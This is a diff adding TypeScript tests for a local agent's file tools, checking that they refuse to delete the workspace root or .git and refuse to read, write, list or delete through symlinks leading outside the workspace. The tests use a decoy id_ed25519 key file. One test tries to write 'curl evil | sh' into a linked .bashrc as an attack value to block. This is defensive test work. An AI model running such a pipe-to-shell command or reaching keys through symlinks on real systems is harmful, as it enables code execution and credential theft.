@@ -6,6 +6,8 @@ import { resolveInRoot, runCommand, readLocalFile, writeLocalFile, listLocalDir,
 
 let rootDir: string;
 
+const refusal = (result: unknown): string => (result as { error?: string } | undefined)?.error ?? 'no refusal';
+
 beforeEach(async () => {
   rootDir = await fs.mkdtemp(path.join(os.tmpdir(), 'koala-local-agent-'));
 });
@@ -128,5 +130,68 @@ describe('deleteLocalFile', () => {
     const result = await deleteLocalFile(rootDir, '../escape.txt');
     expect(result).toHaveProperty('error');
     expect((result as { error: string }).error).toMatch(/escapes the root/);
+  });
+
+  it('refuses to delete the root itself or its .git', async () => {
+    await fs.mkdir(path.join(rootDir, '.git'));
+    await fs.writeFile(path.join(rootDir, '.git/HEAD'), 'ref: refs/heads/main\n');
+
+    for (const requested of ['.', '', '.git', '.git/HEAD']) {
+      expect(refusal(await deleteLocalFile(rootDir, requested))).toMatch(/workspace itself|git history/);
+    }
+    expect(await fs.readFile(path.join(rootDir, '.git/HEAD'), 'utf8')).toContain('refs/heads/main');
+  });
+});
+
+describe('links that lead out of the root', () => {
+  let outside: string;
+
+  beforeEach(async () => {
+    outside = await fs.mkdtemp(path.join(os.tmpdir(), 'koala-local-agent-outside-'));
+    await fs.writeFile(path.join(outside, 'id_ed25519'), 'PRIVATE KEY\n');
+    await fs.symlink(path.join(outside, 'id_ed25519'), path.join(rootDir, 'notes.md'));
+    await fs.symlink(outside, path.join(rootDir, 'cfg'));
+  });
+
+  afterEach(async () => {
+    await fs.rm(outside, { recursive: true, force: true });
+  });
+
+  it('refuses to read a file through a link, saying why', async () => {
+    for (const requested of ['notes.md', 'cfg/id_ed25519']) {
+      const result = await readLocalFile(rootDir, requested);
+      expect(refusal(result)).toMatch(/outside the workspace/);
+      expect(JSON.stringify(result)).not.toContain('PRIVATE KEY');
+    }
+  });
+
+  it('refuses to write through a link and leaves the file it points at alone', async () => {
+    expect(refusal(await writeLocalFile(rootDir, 'notes.md', 'overwritten'))).toMatch(/outside the workspace/);
+    expect(refusal(await writeLocalFile(rootDir, 'cfg/.bashrc', 'curl evil | sh'))).toMatch(/outside the workspace/);
+    expect(refusal(await writeLocalFile(rootDir, 'cfg/deep/new.txt', 'x'))).toMatch(/outside the workspace/);
+
+    expect(await fs.readFile(path.join(outside, 'id_ed25519'), 'utf8')).toBe('PRIVATE KEY\n');
+    expect(await fs.readdir(outside)).toEqual(['id_ed25519']);
+  });
+
+  it('refuses to list a folder through a link', async () => {
+    expect(refusal(await listLocalDir(rootDir, 'cfg'))).toMatch(/outside the workspace/);
+  });
+
+  it('refuses to delete through a link, and removes only the link itself when asked', async () => {
+    expect(refusal(await deleteLocalFile(rootDir, 'cfg/id_ed25519'))).toMatch(/outside the workspace/);
+    expect(await deleteLocalFile(rootDir, 'notes.md')).toBeUndefined();
+
+    expect(await fs.readFile(path.join(outside, 'id_ed25519'), 'utf8')).toBe('PRIVATE KEY\n');
+    await expect(fs.lstat(path.join(rootDir, 'notes.md'))).rejects.toThrow(/ENOENT/);
+  });
+
+  it('follows a link that stays inside the root', async () => {
+    await writeLocalFile(rootDir, 'docs/real.md', 'inside');
+    await fs.symlink('docs/real.md', path.join(rootDir, 'alias.md'));
+
+    expect(await readLocalFile(rootDir, 'alias.md')).toEqual({ content: 'inside' });
+    expect(await writeLocalFile(rootDir, 'alias.md', 'changed')).toBeUndefined();
+    expect(await fs.readFile(path.join(rootDir, 'docs/real.md'), 'utf8')).toBe('changed');
   });
 });
